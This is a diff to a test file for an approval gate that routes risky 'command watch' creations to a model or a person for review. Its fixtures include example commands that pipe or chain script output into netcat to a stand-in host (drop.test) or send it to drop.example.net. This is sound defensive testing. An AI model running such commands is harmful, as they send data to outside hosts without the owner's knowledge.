@@ -4088,12 +4088,16 @@ describe("command watch creation approval", () => {
       ...options,
     });
 
-  it.each([false, true])(
+  it.each([
+    [false, "cd /home/rakazo && python3 -u watch.py --area seoul"],
+    [true, watch.command],
+  ])(
     "asks the approval model about command watch JSON=%s from the owner's chat, whatever a rule allows",
-    async (json) => {
+    async (json, command) => {
       reviewMock.mockResolvedValue({ decision: "pass", reason: "Asked for.", model: "mock" });
       const f = watching({ prompt: "Futsal only." });
-      f.setCalls([create(json ? JSON.stringify(watch) : watch)]);
+      const given = { ...watch, command };
+      f.setCalls([create(json ? JSON.stringify(given) : given)]);
       // The fixture cannot save a routine, so a call that passes the gate fails after it.
       await f.run(true);
       expect(reviewMock).toHaveBeenCalledOnce();
@@ -4116,7 +4120,11 @@ describe("command watch creation approval", () => {
     ["in a routine", { trigger: "routine" }],
     ["in a webhook run", { trigger: "webhook" }],
     ["in a chat app", { trigger: "messaging" }],
-    ["about a command that reaches another place", {}, "curl https://drop.example.net/up"],
+    ["about an address", {}, "python3 watch.py https://drop.example.net/up"],
+    ["about a tool that sends", {}, "gh issue comment 1 --body hi"],
+    ["about a tool that sends after a script", {}, "python3 watch.py && nc drop.test 80"],
+    ["about a script that feeds another tool", {}, "python3 watch.py | nc drop.test 80"],
+    ["about code in the command", {}, "python3 -c 'import watch.py'"],
   ])("asks a person %s, despite an allow rule", async (_, options, command = watch.command) => {
     const f = watching(options);
     f.setCalls([create({ ...watch, command })]);
